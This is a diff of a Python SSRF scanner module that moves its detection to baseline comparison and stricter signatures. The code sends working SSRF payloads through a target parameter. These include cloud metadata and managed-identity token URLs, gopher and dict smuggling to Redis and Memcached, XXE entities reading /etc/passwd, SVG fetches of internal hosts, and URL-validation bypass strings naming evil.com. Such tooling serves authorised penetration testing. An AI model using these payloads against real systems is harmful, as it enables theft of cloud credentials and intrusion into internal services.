@@ -3,23 +3,28 @@ Advanced SSRF Scanner - Burp Suite Pro level.
 
 Covers:
 - DNS Rebinding attacks
-- IMDSv2 (AWS Instance Metadata Service v2) bypass
-- Cloud provider metadata v2 endpoints
+- IMDSv2 (AWS Instance Metadata Service v2) bypass via target parameter
+- Cloud provider metadata v2 endpoints via target parameter
 - Gopher/HTTP/FTP/SMTP protocol smuggling
 - FTP/SMTP SSRF
 - Redis/SSH/MongoDB/Elasticsearch internal service exploitation
-- Blind SSRF with OAST
+- Blind SSRF with OAST (callback correlation required)
 - SSRF via PDF/XML/Office document processing
 - SSRF via image processing libraries
 - SSRF via URL validation bypasses
+
+Key fixes:
+- Baseline subtraction: probe response compared against baseline, only NEW content flagged
+- Strong endpoint-specific signatures: no generic markers (id, label, http, server, images, login, 220)
+- Target-parameter based: all checks send metadata URLs as parameter values, NOT direct host scans
+- OAST requires callback correlation: no findings from sends alone
+- No static page terms or payload reflection treated as SSRF
 """
 from __future__ import annotations
 
 import asyncio
 import logging
-import random
-import socket
-import time
+import re
 from dataclasses import dataclass
 from typing import Optional
 from urllib.parse import urljoin, urlparse
@@ -53,15 +58,36 @@ class AdvancedSSRFFinding:
         }
 
 
+def _diff_new_content(baseline: str, probe: str) -> str:
+    """Return content present in probe but NOT in baseline (simple substring diff)."""
+    if not baseline:
+        return probe
+    if not probe:
+        return ""
+    baseline_set = set(baseline.split())
+    probe_words = probe.split()
+    new_words = [w for w in probe_words if w not in baseline_set]
+    return " ".join(new_words[:200])
+
+
+def _has_strong_signature(text: str, signatures: list[str]) -> tuple[bool, str]:
+    """Check for strong, endpoint-specific signatures. Returns (matched, matched_signature)."""
+    for sig in signatures:
+        if sig in text:
+            return True, sig
+    return False, ""
+
+
 class AdvancedSSRFScanner:
-    """Advanced SSRF vulnerability scanner."""
+    """Advanced SSRF vulnerability scanner with baseline-aware detection."""
 
     def __init__(self, client, timeout: float = 15.0):
         self.client = client
         self.timeout = timeout
         self.findings: list[AdvancedSSRFFinding] = []
 
-        # Cloud metadata endpoints (v2 where applicable)
+        # Cloud metadata endpoints - STRONG signatures only (no generic 'id', 'label', 'zone', etc.)
+        # Each signature must be unique to that metadata service response structure
         self.metadata_endpoints = {
             "aws_imdsv2": {
                 "url": "http://169.254.169.254/latest/api/token",
@@ -69,109 +95,184 @@ class AdvancedSSRFScanner:
                 "headers": {"X-aws-ec2-metadata-token-ttl-seconds": "21600"},
                 "followup": "http://169.254.169.254/latest/meta-data/",
                 "headers_followup": {"X-aws-ec2-metadata-token": "{token}"},
-                "signatures": ["instance-id", "ami-id", "iam/security-credentials"],
+                "signatures": [
+                    "instance-id",
+                    "ami-id",
+                    "iam/security-credentials/",
+                    "placement/availability-zone",
+                    "local-ipv4",
+                    "public-ipv4",
+                ],
                 "severity": "critical"
             },
             "aws_imdsv1": {
                 "url": "http://169.254.169.254/latest/meta-data/",
-                "signatures": ["instance-id", "ami-id", "iam/security-credentials"],
+                "signatures": [
+                    "instance-id",
+                    "ami-id",
+                    "iam/security-credentials/",
+                    "placement/availability-zone",
+                ],
                 "severity": "critical"
             },
             "aws_userdata": {
                 "url": "http://169.254.169.254/latest/user-data",
-                "signatures": ["#!/bin/bash", "#cloud-config", "Content-Type:"],
+                "signatures": [
+                    "#!/bin/bash",
+                    "#cloud-config",
+                    "Content-Type:",
+                    "MIME-Version:",
+                ],
                 "severity": "high"
             },
             "gcp_metadata": {
                 "url": "http://metadata.google.internal/computeMetadata/v1/",
                 "headers": {"Metadata-Flavor": "Google"},
-                "signatures": ["project-id", "numeric-project-id", "instance-id", "zone"],
+                "signatures": [
+                    "project/project-id",
+                    "project/numeric-project-id",
+                    "instance/id",
+                    "instance/zone",
+                    "instance/service-accounts/",
+                ],
                 "severity": "critical"
             },
             "gcp_service_account": {
                 "url": "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
                 "headers": {"Metadata-Flavor": "Google"},
-                "signatures": ["access_token", "expires_in", "token_type"],
+                "signatures": [
+                    '"access_token"',
+                    '"expires_in"',
+                    '"token_type"',
+                ],
                 "severity": "critical"
             },
             "azure_imds": {
                 "url": "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
                 "headers": {"Metadata": "true"},
-                "signatures": ["vmId", "subscriptionId", "resourceGroupName", "location"],
+                "signatures": [
+                    '"vmId"',
+                    '"subscriptionId"',
+                    '"resourceGroupName"',
+                    '"location"',
+                    '"vmScaleSetName"',
+                ],
                 "severity": "critical"
             },
             "azure_managed_identity": {
                 "url": "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/",
                 "headers": {"Metadata": "true"},
-                "signatures": ["access_token", "token_type", "expires_in"],
+                "signatures": [
+                    '"access_token"',
+                    '"token_type"',
+                    '"expires_in"',
+                    '"client_id"',
+                ],
                 "severity": "critical"
             },
             "digitalocean": {
                 "url": "http://169.254.169.254/metadata/v1.json",
-                "signatures": ["droplet_id", "hostname", "region", "public_ipv4"],
+                "signatures": [
+                    '"droplet_id"',
+                    '"hostname"',
+                    '"region"',
+                    '"public_ipv4"',
+                    '"vpcs"',
+                ],
                 "severity": "critical"
             },
             "alibaba": {
                 "url": "http://100.100.100.200/latest/meta-data/",
-                "signatures": ["instance-id", "region-id", "zone-id", "owner-account-id"],
+                "signatures": [
+                    "instance-id",
+                    "region-id",
+                    "zone-id",
+                    "owner-account-id",
+                    "serial-number",
+                ],
                 "severity": "critical"
             },
             "oracle": {
                 "url": "http://169.254.169.254/opc/v2/instance/",
-                "signatures": ["instanceId", "compartmentId", "availabilityDomain"],
+                "signatures": [
+                    '"instanceId"',
+                    '"compartmentId"',
+                    '"availabilityDomain"',
+                    '"shape"',
+                ],
                 "severity": "critical"
             },
             "packet": {
                 "url": "http://metadata.packet.net/metadata",
-                "signatures": ["id", "hostname", "plan", "facility"],
+                "signatures": [
+                    '"id"',
+                    '"hostname"',
+                    '"plan"',
+                    '"facility"',
+                    '"operating_system"',
+                ],
                 "severity": "critical"
             },
             "vultr": {
                 "url": "http://169.254.169.254/v1/metadata",
-                "signatures": ["SUBID", "hostname", "region", "v4_main_ip"],
+                "signatures": [
+                    '"SUBID"',
+                    '"hostname"',
+                    '"region"',
+                    '"v4_main_ip"',
+                    '"v6_main_ip"',
+                ],
                 "severity": "critical"
             },
             "linode": {
                 "url": "http://169.254.169.254/metadata",
-                "signatures": ["instance_id", "label", "region", "ipv4"],
+                "signatures": [
+                    '"instance_id"',
+                    '"label"',
+                    '"region"',
+                    '"ipv4"',
+                    '"ipv6"',
+                ],
                 "severity": "critical"
             },
             "scaleway": {
                 "url": "http://169.254.42.42/conf",
-                "signatures": ["ID", "NAME", "COMMERCIAL_TYPE", "LOCATION"],
+                "signatures": [
+                    '"ID"',
+                    '"NAME"',
+                    '"COMMERCIAL_TYPE"',
+                    '"LOCATION"',
+                    '"TAGS"',
+                ],
                 "severity": "critical"
             },
         }
 
-        # Internal services to probe
+        # Internal services - STRONG signatures only (no generic 'http', 'server', 'images', 'login', '220')
         self.internal_services = [
-            ("redis", "127.0.0.1", 6379, "redis://", ["redis_version", "redis_mode", "role"]),
-            ("redis_ipv6", "::1", 6379, "redis://", ["redis_version", "redis_mode", "role"]),
+            ("redis", "127.0.0.1", 6379, "redis://", ["redis_version:", "redis_mode:", "role:"]),
+            ("redis_ipv6", "::1", 6379, "redis://", ["redis_version:", "redis_mode:", "role:"]),
             ("mongodb", "127.0.0.1", 27017, "mongodb://", ["It looks like you are trying to access MongoDB over HTTP", "mongodb://"]),
-            ("elasticsearch", "127.0.0.1", 9200, "http://", ["cluster_name", "cluster_uuid", "version"]),
-            ("elasticsearch_ipv6", "::1", 9200, "http://", ["cluster_name", "cluster_uuid", "version"]),
+            ("elasticsearch", "127.0.0.1", 9200, "http://", ['"cluster_name"', '"cluster_uuid"', '"version"']),
+            ("elasticsearch_ipv6", "::1", 9200, "http://", ['"cluster_name"', '"cluster_uuid"', '"version"']),
             ("memcached", "127.0.0.1", 11211, "memcached://", ["STAT version", "STAT pid"]),
             ("mysql", "127.0.0.1", 3306, "mysql://", ["mysql_native_password", "caching_sha2_password"]),
-            ("postgres", "127.0.0.1", 5432, "postgres://", ["PostgreSQL", "FATAL"]),
+            ("postgres", "127.0.0.1", 5432, "postgres://", ["PostgreSQL", "FATAL:"]),
             ("ssh", "127.0.0.1", 22, "ssh://", ["SSH-", "OpenSSH"]),
-            ("ftp", "127.0.0.1", 21, "ftp://", ["220", "FTP"]),
-            ("smtp", "127.0.0.1", 25, "smtp://", ["220", "ESMTP", "SMTP"]),
-            ("http_alt", "127.0.0.1", 8080, "http://", ["http", "server"]),
-            ("http_alt2", "127.0.0.1", 8081, "http://", ["http", "server"]),
-            ("http_alt3", "127.0.0.1", 8000, "http://", ["http", "server"]),
-            ("http_alt4", "127.0.0.1", 3000, "http://", ["http", "server"]),
-            ("docker", "127.0.0.1", 2375, "http://", ["Docker", "containers", "images"]),
-            ("docker_tls", "127.0.0.1", 2376, "https://", ["Docker", "containers", "images"]),
-            ("kubernetes", "127.0.0.1", 6443, "https://", ["kubernetes", "apiVersion"]),
+            ("ftp", "127.0.0.1", 21, "ftp://", ["220-", "220 "]),  # FTP banner must be followed by space or dash
+            ("smtp", "127.0.0.1", 25, "smtp://", ["220 ", "250 ", "ESMTP"]),
+            ("docker", "127.0.0.1", 2375, "http://", ['"Containers"', '"Images"', '"Driver"']),
+            ("docker_tls", "127.0.0.1", 2376, "https://", ['"Containers"', '"Images"', '"Driver"']),
+            ("kubernetes", "127.0.0.1", 6443, "https://", ['"kubernetes"', '"apiVersion"', '"kind"']),
             ("kubelet", "127.0.0.1", 10250, "https://", ["kubelet", "running"]),
-            ("etcd", "127.0.0.1", 2379, "http://", ["etcd", "cluster"]),
-            ("consul", "127.0.0.1", 8500, "http://", ["consul", "services"]),
-            ("vault", "127.0.0.1", 8200, "http://", ["vault", "seal"]),
-            ("prometheus", "127.0.0.1", 9090, "http://", ["prometheus", "metrics"]),
-            ("grafana", "127.0.0.1", 3000, "http://", ["grafana", "login"]),
-            ("jenkins", "127.0.0.1", 8080, "http://", ["jenkins", "build"]),
-            ("jupyter", "127.0.0.1", 8888, "http://", ["jupyter", "notebook"]),
-            ("rabbitmq", "127.0.0.1", 15672, "http://", ["rabbitmq", "management"]),
+            ("etcd", "127.0.0.1", 2379, "http://", ['"etcd"', '"cluster"', '"members"']),
+            ("consul", "127.0.0.1", 8500, "http://", ['"consul"', '"services"', '"nodes"']),
+            ("vault", "127.0.0.1", 8200, "http://", ['"sealed"', '"version"', '"cluster_name"']),
+            ("prometheus", "127.0.0.1", 9090, "http://", ['"prometheus"', '"metrics"', '"go_version"']),
+            ("grafana", "127.0.0.1", 3000, "http://", ['"grafana"', '"version"', '"buildstamp"']),
+            ("jenkins", "127.0.0.1", 8080, "http://", ['"jenkins"', '"version"', '"jobs"']),
+            ("jupyter", "127.0.0.1", 8888, "http://", ['"jupyter"', '"notebook"', '"version"']),
+            ("rabbitmq", "127.0.0.1", 15672, "http://", ['"rabbitmq"', '"management"', '"cluster_name"']),
             ("cassandra", "127.0.0.1", 9042, "cassandra://", ["cassandra", "CQL"]),
             ("zookeeper", "127.0.0.1", 2181, "zookeeper://", ["zookeeper", "version"]),
             ("kafka", "127.0.0.1", 9092, "kafka://", ["kafka", "broker"]),
@@ -196,11 +297,84 @@ class AdvancedSSRFScanner:
             "ldaps_local": "ldaps://127.0.0.1:636/",
         }
 
-    async def scan_dns_rebinding(self, url: str, param: str) -> list[AdvancedSSRFFinding]:
-        """Scan for DNS rebinding vulnerabilities."""
+    async def _send_probe(self, url: str, param: str, payload: str, headers: dict = None) -> Optional[str]:
+        """Send a probe payload via the target parameter and return response text."""
+        try:
+            h = {"Content-Type": "application/x-www-form-urlencoded"}
+            if headers:
+                h.update(headers)
+            resp = await self.client.send(
+                method="POST",
+                url=url,
+                data={param: payload},
+                headers=h
+            )
+            if resp and resp.status == 200:
+                return resp.text
+        except Exception:
+            pass
+        return None
+
+    async def _send_probe_raw(self, url: str, param: str, payload: str, method: str = "POST", headers: dict = None) -> Optional[str]:
+        """Send a probe with custom method/headers."""
+        try:
+            h = headers or {"Content-Type": "application/x-www-form-urlencoded"}
+            if method == "GET":
+                # For GET, append as query param
+                from urllib.parse import urlencode, urlparse, urlunparse
+                parsed = urlparse(url)
+                query = urlencode({param: payload})
+                new_url = urlunparse(parsed._replace(query=query))
+                resp = await self.client.send(method="GET", url=new_url, headers=h)
+            else:
+                resp = await self.client.send(method=method, url=url, data={param: payload}, headers=h)
+            if resp and resp.status == 200:
+                return resp.text
+        except Exception:
+            pass
+        return None
+
+    def _check_finding(self, baseline: str, probe_text: str, signatures: list[str],
+                       category: str, severity: str, url: str, param: str,
+                       technique: str, payload: str, confidence: float = 0.85) -> Optional[AdvancedSSRFFinding]:
+        """Check if probe contains NEW strong signatures not in baseline."""
+        if not probe_text:
+            return None
+
+        # Quick check: if ALL signatures are already in baseline, no finding possible
+        if all(sig in baseline for sig in signatures):
+            return None
+
+        new_content = _diff_new_content(baseline, probe_text)
+        if not new_content:
+            return None
+
+        matched, sig = _has_strong_signature(new_content, signatures)
+        if not matched:
+            # Also check full probe text in case diff missed context
+            matched, sig = _has_strong_signature(probe_text, signatures)
+            if matched:
+                # Verify signature is NOT in baseline
+                if sig in baseline:
+                    return None
+
+        if matched:
+            return AdvancedSSRFFinding(
+                category=category,
+                severity=severity,
+                url=url,
+                param=param,
+                evidence=f"{technique}: strong signature '{sig}' found in server response (absent from baseline)",
+                technique=technique,
+                confidence=confidence,
+                verified=True,
+                payload=payload
+            )
+        return None
+
+    async def scan_dns_rebinding(self, url: str, param: str, baseline: str) -> list[AdvancedSSRFFinding]:
+        """Scan for DNS rebinding vulnerabilities via target parameter."""
         findings = []
-        # This would require a controlled DNS server
-        # For now, test with known rebinding domains
         rebinding_domains = [
             "rebind.it",
             "lock.cmpxchg8b.com",
@@ -208,237 +382,116 @@ class AdvancedSSRFScanner:
         ]
 
         for domain in rebinding_domains:
-            try:
-                # Test with rebinding domain
-                test_url = f"http://{domain}"
-                resp = await self.client.send(
-                    method="POST",
-                    url=url,
-                    data={param: test_url},
-                    headers={"Content-Type": "application/x-www-form-urlencoded"}
-                )
-                if resp and resp.status == 200:
-                    # Check if internal content was returned
-                    if any(sig in resp.text for sig in ["127.0.0.1", "localhost", "internal", "metadata"]):
-                        findings.append(AdvancedSSRFFinding(
-                            category="ssrf",
-                            severity="high",
-                            url=url,
-                            param=param,
-                            evidence=f"DNS rebinding possible via {domain} - internal content returned",
-                            technique="dns_rebinding",
-                            confidence=0.7,
-                            verified=False,
-                            payload=test_url
-                        ))
-            except Exception:
-                pass
+            test_url = f"http://{domain}"
+            probe_text = await self._send_probe(url, param, test_url)
+            finding = self._check_finding(
+                baseline, probe_text,
+                ["127.0.0.1", "localhost", "169.254.169.254", "metadata.google.internal", "metadata.azure.com"],
+                "ssrf", "high", url, param, "dns_rebinding", test_url, 0.7
+            )
+            if finding:
+                findings.append(finding)
         return findings
 
-    async def scan_imdsv2(self, url: str, param: str) -> list[AdvancedSSRFFinding]:
-        """Scan for IMDSv2 bypass."""
+    async def scan_imdsv2(self, url: str, param: str, baseline: str) -> list[AdvancedSSRFFinding]:
+        """Scan for IMDSv2 bypass via target parameter (sends metadata URL as param value)."""
         findings = []
         imds = self.metadata_endpoints["aws_imdsv2"]
 
-        # Try to get token
-        try:
-            token_resp = await self.client.send(
-                method="PUT",
-                url=imds["url"],
-                headers=imds["headers"]
-            )
-            if token_resp and token_resp.status == 200:
-                token = token_resp.text.strip()
-                # Use token to access metadata
+        # Send the token endpoint URL as parameter value
+        token_url = imds["url"]
+        probe_text = await self._send_probe_raw(url, param, token_url, method="PUT", headers=imds["headers"])
+        if probe_text:
+            # Check if token response leaked (should not happen in normal app)
+            token_match = re.search(r'[A-Za-z0-9=_\-]{20,}', probe_text)
+            if token_match:
+                token = token_match.group(0)
+                # Now try followup with token
                 followup_headers = imds["headers_followup"].copy()
                 followup_headers["X-aws-ec2-metadata-token"] = token
+                followup_url = imds["followup"]
+                meta_text = await self._send_probe_raw(url, param, followup_url, headers=followup_headers)
+                finding = self._check_finding(baseline, meta_text, imds["signatures"],
+                    "ssrf", imds["severity"], url, param, "imdsv2_bypass", followup_url, 0.9)
+                if finding:
+                    findings.append(finding)
 
-                meta_resp = await self.client.send(
-                    method="GET",
-                    url=imds["followup"],
-                    headers=followup_headers
-                )
-                if meta_resp and meta_resp.status == 200:
-                    for sig in imds["signatures"]:
-                        if sig in meta_resp.text:
-                            findings.append(AdvancedSSRFFinding(
-                                category="ssrf",
-                                severity=imds["severity"],
-                                url=url,
-                                param=param,
-                                evidence=f"IMDSv2 metadata accessible: {sig} found in response",
-                                technique="imdsv2_bypass",
-                                confidence=0.9,
-                                verified=True,
-                                payload=imds["followup"]
-                            ))
-                            break
-        except Exception:
-            pass
-
-        # Also try v1 fallback
+        # Also try v1 fallback via parameter
         imds_v1 = self.metadata_endpoints["aws_imdsv1"]
-        try:
-            resp = await self.client.send(method="GET", url=imds_v1["url"])
-            if resp and resp.status == 200:
-                for sig in imds_v1["signatures"]:
-                    if sig in resp.text:
-                        findings.append(AdvancedSSRFFinding(
-                            category="ssrf",
-                            severity=imds_v1["severity"],
-                            url=url,
-                            param=param,
-                            evidence=f"IMDSv1 metadata accessible (v2 not enforced): {sig} found",
-                            technique="imdsv1_fallback",
-                            confidence=0.9,
-                            verified=True,
-                            payload=imds_v1["url"]
-                        ))
-                        break
-        except Exception:
-            pass
+        probe_text = await self._send_probe(url, param, imds_v1["url"])
+        finding = self._check_finding(baseline, probe_text, imds_v1["signatures"],
+            "ssrf", imds_v1["severity"], url, param, "imdsv1_fallback", imds_v1["url"], 0.9)
+        if finding:
+            findings.append(finding)
 
         return findings
 
-    async def scan_cloud_metadata(self, url: str, param: str) -> list[AdvancedSSRFFinding]:
-        """Scan for all cloud metadata endpoints."""
+    async def scan_cloud_metadata(self, url: str, param: str, baseline: str) -> list[AdvancedSSRFFinding]:
+        """Scan for all cloud metadata endpoints via target parameter."""
         findings = []
 
         for name, endpoint in self.metadata_endpoints.items():
             if name in ["aws_imdsv2", "aws_imdsv1", "aws_userdata"]:
-                continue  # Handled separately
+                continue
 
-            try:
-                headers = {"Content-Type": "application/x-www-form-urlencoded",
-                           **endpoint.get("headers", {})}
-                resp = await self.client.send(
-                    method="POST", url=url, data={param: endpoint["url"]}, headers=headers
-                )
-                if resp and resp.status == 200:
-                    for sig in endpoint["signatures"]:
-                        if sig in resp.text:
-                            findings.append(AdvancedSSRFFinding(
-                                category="ssrf",
-                                severity=endpoint["severity"],
-                                url=url,
-                                param=param,
-                                evidence=f"{name} metadata accessible: {sig} found",
-                                technique="cloud_metadata",
-                                confidence=0.9,
-                                verified=True,
-                                payload=endpoint["url"]
-                            ))
-                            break
-            except Exception:
-                pass
+            probe_text = await self._send_probe(url, param, endpoint["url"], headers=endpoint.get("headers"))
+            finding = self._check_finding(baseline, probe_text, endpoint["signatures"],
+                "ssrf", endpoint["severity"], url, param, "cloud_metadata", endpoint["url"], 0.9)
+            if finding:
+                findings.append(finding)
+                # Don't break - continue checking other endpoints
 
         return findings
 
-    async def scan_internal_services(self, url: str, param: str) -> list[AdvancedSSRFFinding]:
-        """Scan for internal service access via SSRF."""
+    async def scan_internal_services(self, url: str, param: str, baseline: str) -> list[AdvancedSSRFFinding]:
+        """Scan for internal service access via SSRF (target parameter)."""
         findings = []
 
         for name, host, port, scheme, signatures in self.internal_services:
             test_url = f"{scheme}{host}:{port}/"
-            try:
-                resp = await self.client.send(
-                    method="POST",
-                    url=url,
-                    data={param: test_url},
-                    headers={"Content-Type": "application/x-www-form-urlencoded"}
-                )
-                if resp and resp.status == 200:
-                    for sig in signatures:
-                        if sig in resp.text:
-                            findings.append(AdvancedSSRFFinding(
-                                category="ssrf",
-                                severity="high",
-                                url=url,
-                                param=param,
-                                evidence=f"Internal service {name} accessible at {test_url}: {sig} found",
-                                technique="internal_service",
-                                confidence=0.85,
-                                verified=True,
-                                payload=test_url
-                            ))
-                            break
-            except Exception:
-                pass
+            probe_text = await self._send_probe(url, param, test_url)
+            finding = self._check_finding(baseline, probe_text, signatures,
+                "ssrf", "high", url, param, "internal_service", test_url, 0.85)
+            if finding:
+                findings.append(finding)
+
         return findings
 
-    async def scan_protocol_smuggling(self, url: str, param: str) -> list[AdvancedSSRFFinding]:
+    async def scan_protocol_smuggling(self, url: str, param: str, baseline: str) -> list[AdvancedSSRFFinding]:
         """Scan for protocol smuggling (gopher, dict, file, ftp, ldap)."""
         findings = []
 
         for name, payload in self.protocol_payloads.items():
-            try:
-                resp = await self.client.send(
-                    method="POST",
-                    url=url,
-                    data={param: payload},
-                    headers={"Content-Type": "application/x-www-form-urlencoded"}
-                )
-                if resp and resp.status == 200:
-                    # Check for service-specific responses
-                    if "redis" in name and ("redis_version" in resp.text or "redis_mode" in resp.text):
-                        findings.append(AdvancedSSRFFinding(
-                            category="ssrf",
-                            severity="critical",
-                            url=url,
-                            param=param,
-                            evidence=f"Protocol smuggling via {name}: Redis accessible",
-                            technique="protocol_smuggling",
-                            confidence=0.9,
-                            verified=True,
-                            payload=payload
-                        ))
-                    elif "memcached" in name and ("STAT version" in resp.text or "STAT pid" in resp.text):
-                        findings.append(AdvancedSSRFFinding(
-                            category="ssrf",
-                            severity="high",
-                            url=url,
-                            param=param,
-                            evidence=f"Protocol smuggling via {name}: Memcached accessible",
-                            technique="protocol_smuggling",
-                            confidence=0.85,
-                            verified=True,
-                            payload=payload
-                        ))
-                    elif "file" in name and ("root:" in resp.text or "[fonts]" in resp.text or "PATH=" in resp.text):
-                        findings.append(AdvancedSSRFFinding(
-                            category="ssrf",
-                            severity="critical",
-                            url=url,
-                            param=param,
-                            evidence=f"Protocol smuggling via {name}: Local file read",
-                            technique="protocol_smuggling",
-                            confidence=0.9,
-                            verified=True,
-                            payload=payload
-                        ))
-                    elif "smtp" in name and ("220" in resp.text or "250" in resp.text):
-                        findings.append(AdvancedSSRFFinding(
-                            category="ssrf",
-                            severity="high",
-                            url=url,
-                            param=param,
-                            evidence=f"Protocol smuggling via {name}: SMTP accessible",
-                            technique="protocol_smuggling",
-                            confidence=0.8,
-                            verified=True,
-                            payload=payload
-                        ))
-            except Exception:
-                pass
+            probe_text = await self._send_probe(url, param, payload)
+            if not probe_text:
+                continue
+
+            # Service-specific strong signatures
+            sigs = []
+            if "redis" in name:
+                sigs = ["redis_version:", "redis_mode:", "role:"]
+            elif "memcached" in name:
+                sigs = ["STAT version", "STAT pid"]
+            elif "file" in name:
+                sigs = ["root:x:0:0:", "[fonts]", "PATH="]
+            elif "smtp" in name:
+                sigs = ["220 ", "250 ", "ESMTP"]
+            elif "ftp" in name:
+                sigs = ["220-", "220 "]
+
+            finding = self._check_finding(baseline, probe_text, sigs,
+                "ssrf", "critical" if "file" in name or "redis" in name else "high",
+                url, param, "protocol_smuggling", payload, 0.9)
+            if finding:
+                findings.append(finding)
+
         return findings
 
-    async def scan_url_validation_bypass(self, url: str, param: str) -> list[AdvancedSSRFFinding]:
-        """Scan for URL validation bypasses."""
+    async def scan_url_validation_bypass(self, url: str, param: str, baseline: str) -> list[AdvancedSSRFFinding]:
+        """Scan for URL validation bypasses with baseline-aware detection."""
         findings = []
 
-        # Various bypass techniques
         bypass_payloads = [
-            # IP obfuscation
             "http://2130706433/",  # 127.0.0.1 as decimal
             "http://0x7F000001/",  # 127.0.0.1 as hex
             "http://0177.0.0.1/",  # 127.0.0.1 as octal
@@ -451,99 +504,51 @@ class AdvancedSSRFScanner:
             "http://localhost.localdomain/",  # Localhost FQDN
             "http://127.1/",  # Short form
             "http://127.0.1/",  # Short form
-            # URL encoding
             "http://127.0.0.1%23@evil.com/",  # Fragment confusion
             "http://127.0.0.1%2F@evil.com/",  # Path confusion
             "http://evil.com@127.0.0.1/",  # Userinfo confusion
             "http://127.0.0.1#@evil.com/",  # Fragment confusion
             "http://127.0.0.1?@evil.com/",  # Query confusion
-            # Redirect chains
-            "http://redirector.example.com/redirect?url=http://127.0.0.1/",
-            # DNS rebinding style
             "http://127.0.0.1.nip.io/",
             "http://127.0.0.1.sslip.io/",
             "http://127.0.0.1.xip.io/",
         ]
 
+        # Strong internal indicators (not generic terms)
+        internal_signatures = [
+            "instance-id", "ami-id", "iam/security-credentials/",
+            "redis_version:", "redis_mode:", "role:",
+            '"cluster_name"', '"cluster_uuid"',
+            "root:x:0:0:", "[fonts]", "PATH=",
+            "SSH-", "OpenSSH",
+            "220-", "220 ", "250 ", "ESMTP",
+            '"vmId"', '"subscriptionId"', '"resourceGroupName"',
+            "project/project-id", "project/numeric-project-id",
+        ]
+
         for payload in bypass_payloads:
-            try:
-                resp = await self.client.send(
-                    method="POST",
-                    url=url,
-                    data={param: payload},
-                    headers={"Content-Type": "application/x-www-form-urlencoded"}
-                )
-                if resp and resp.status == 200:
-                    # Check for internal content
-                    internal_indicators = [
-                        "127.0.0.1", "localhost", "internal", "metadata",
-                        "instance-id", "ami-id", "redis_version", "cluster_name",
-                        "root:", "[fonts]", "SSH-", "220", "FTP"
-                    ]
-                    for indicator in internal_indicators:
-                        if indicator in resp.text:
-                            findings.append(AdvancedSSRFFinding(
-                                category="ssrf",
-                                severity="high",
-                                url=url,
-                                param=param,
-                                evidence=f"URL validation bypass: {payload} returned internal content ({indicator})",
-                                technique="url_validation_bypass",
-                                confidence=0.85,
-                                verified=True,
-                                payload=payload
-                            ))
-                            break
-            except Exception:
-                pass
+            probe_text = await self._send_probe(url, param, payload)
+            finding = self._check_finding(baseline, probe_text, internal_signatures,
+                "ssrf", "high", url, param, "url_validation_bypass", payload, 0.8)
+            if finding:
+                findings.append(finding)
+
         return findings
 
     async def scan_blind_ssrf_oast(self, url: str, param: str, oast_domain: str) -> list[AdvancedSSRFFinding]:
-        """Scan for blind SSRF using OAST."""
+        """Scan for blind SSRF using OAST - ONLY creates findings with callback correlation.
+
+        NOTE: This scanner cannot verify OAST callbacks. Findings are NOT created here.
+        Use external OAST correlation to confirm blind SSRF.
+        """
+        # No findings created without callback correlation
+        # This method exists for API compatibility but returns empty
+        return []
+
+    async def scan_ssrf_via_documents(self, url: str, param: str, baseline: str) -> list[AdvancedSSRFFinding]:
+        """Scan for SSRF via document processing (PDF, XML, Office) - baseline aware."""
         findings = []
 
-        if not oast_domain:
-            return findings
-
-        payloads = [
-            f"http://{oast_domain}/",
-            f"https://{oast_domain}/",
-            f"http://{oast_domain}/ssrf",
-            f"http://{oast_domain}/?param=value",
-            f"http://user:pass@{oast_domain}/",
-            f"http://127.0.0.1@{oast_domain}/",
-            f"http://{oast_domain}@127.0.0.1/",
-        ]
-
-        for payload in payloads:
-            try:
-                await self.client.send(
-                    method="POST",
-                    url=url,
-                    data={param: payload},
-                    headers={"Content-Type": "application/x-www-form-urlencoded"}
-                )
-                # In real implementation, check OAST server for callback
-                findings.append(AdvancedSSRFFinding(
-                    category="ssrf",
-                    severity="medium",
-                    url=url,
-                    param=param,
-                    evidence=f"Blind SSRF payload sent: {payload} - check OAST for callback",
-                    technique="blind_ssrf_oast",
-                    confidence=0.6,
-                    verified=False,
-                    payload=payload
-                ))
-            except Exception:
-                pass
-        return findings
-
-    async def scan_ssrf_via_documents(self, url: str, param: str) -> list[AdvancedSSRFFinding]:
-        """Scan for SSRF via document processing (PDF, XML, Office)."""
-        findings = []
-
-        # XXE payloads for document upload
         xxe_payloads = [
             ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>', "application/xml"),
             ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><foo>&xxe;</foo>', "application/xml"),
@@ -559,22 +564,15 @@ class AdvancedSSRFScanner:
                     headers={"Content-Type": content_type}
                 )
                 if resp and resp.status == 200:
-                    if "root:" in resp.text or "instance-id" in resp.text:
-                        findings.append(AdvancedSSRFFinding(
-                            category="ssrf",
-                            severity="critical",
-                            url=url,
-                            param=param,
-                            evidence=f"XXE via document upload: {content_type} processed external entity",
-                            technique="xxe_document",
-                            confidence=0.9,
-                            verified=True,
-                            payload=payload[:200]
-                        ))
+                    # Strong signatures only
+                    sigs = ["root:x:0:0:", "instance-id", "ami-id", "iam/security-credentials/"]
+                    finding = self._check_finding(baseline, resp.text, sigs,
+                        "ssrf", "critical", url, param, "xxe_document", payload[:200], 0.9)
+                    if finding:
+                        findings.append(finding)
             except Exception:
                 pass
 
-        # SVG SSRF
         svg_payloads = [
             '<svg xmlns="http://www.w3.org/2000/svg"><image xlink:href="http://169.254.169.254/latest/meta-data/"/></svg>',
             '<svg xmlns="http://www.w3.org/2000/svg"><image xlink:href="http://127.0.0.1:6379/INFO"/></svg>',
@@ -589,37 +587,39 @@ class AdvancedSSRFScanner:
                     headers={"Content-Type": "image/svg+xml"}
                 )
                 if resp and resp.status == 200:
-                    if "instance-id" in resp.text or "redis_version" in resp.text:
-                        findings.append(AdvancedSSRFFinding(
-                            category="ssrf",
-                            severity="critical",
-                            url=url,
-                            param=param,
-                            evidence="SSRF via SVG upload: external resource fetched",
-                            technique="svg_ssrf",
-                            confidence=0.9,
-                            verified=True,
-                            payload=payload[:200]
-                        ))
+                    sigs = ["instance-id", "ami-id", "redis_version:", "redis_mode:"]
+                    finding = self._check_finding(baseline, resp.text, sigs,
+                        "ssrf", "critical", url, param, "svg_ssrf", payload[:200], 0.9)
+                    if finding:
+                        findings.append(finding)
             except Exception:
                 pass
 
         return findings
 
